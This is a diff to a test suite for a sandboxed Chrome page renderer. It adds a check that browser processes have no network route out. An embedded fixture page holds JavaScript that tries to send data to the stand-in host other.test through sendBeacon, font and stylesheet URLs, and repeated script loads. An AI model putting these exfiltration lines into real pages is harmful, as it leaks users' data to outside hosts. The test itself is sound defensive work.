@@ -1,5 +1,6 @@
 """Pages that need a browser, and pages that try to use it against us. Every test here starts a real Chrome."""
 
+import contextlib
 import json
 import os
 import signal
@@ -220,8 +221,8 @@ document.head.insertAdjacentHTML('beforeend', '<link rel=stylesheet href="http:/
   + '<style>@font-face{font-family:f;src:url(http://other.test/f.woff?' + what + ')} h1{font-family:f}</style>');
 navigator.sendBeacon('http://other.test/b?' + what);
 const load = u => { const s = document.createElement('script'); s.src = u; document.head.append(s); };
-for (let i = 0; i < 60; i++) load('http://other.test/lib.js?n=' + i + '&d=' + what);
 load('http://other.test/lib.js?' + 'x'.repeat(400));
+for (let i = 0; i < 60; i++) load('http://other.test/lib.js?n=' + i + '&d=' + what);
 document.body.insertAdjacentHTML('beforeend', '<a href="http://other.test/told?' + what + '">x</a>');
 </script>"""
 
@@ -285,6 +286,25 @@ def test_a_page_cannot_fill_the_disk_with_refusals():
     out = RENDERER.render(HOME + "/", body, {}, nothing, lambda: None, 100_000, 60.0, Reach(("shop.test",)))
     note = out.note()
     assert len(note["refused"]) == 100 and note["refused_total"] >= 400
+
+
+def test_every_process_of_the_browser_is_on_a_network_with_no_way_out():
+    """Looked at from outside: the proxy setting alone would stop the same attempts, and a hole in Chrome ignores it."""
+    seen = {}
+
+    def guard():
+        for pid in renderer._below(RENDERER.browsers["net"].pid) if "net" in RENDERER.browsers else ():
+            with contextlib.suppress(OSError):
+                net = os.readlink(f"/proc/{pid}/ns/net")
+                lines = Path(f"/proc/{pid}/net/dev").read_text().splitlines()[2:]
+                name = Path(f"/proc/{pid}/comm").read_text().strip()
+                seen[name] = (net, [line.split(":")[0].strip() for line in lines])
+    body = b"<script>const end = Date.now() + 1500; while (Date.now() < end) {}</script>"
+    RENDERER.render(HOME + "/", body, {}, nothing, guard, 10 ** 6, 60.0, owner="net")
+    RENDERER.leave("net")
+    ours = os.readlink("/proc/self/ns/net")
+    chrome = {name: found for name, found in seen.items() if name.startswith("chrom")}
+    assert chrome and all(net != ours and devices == ["lo"] for net, devices in chrome.values()), seen
 
 
 def nothing(*_):
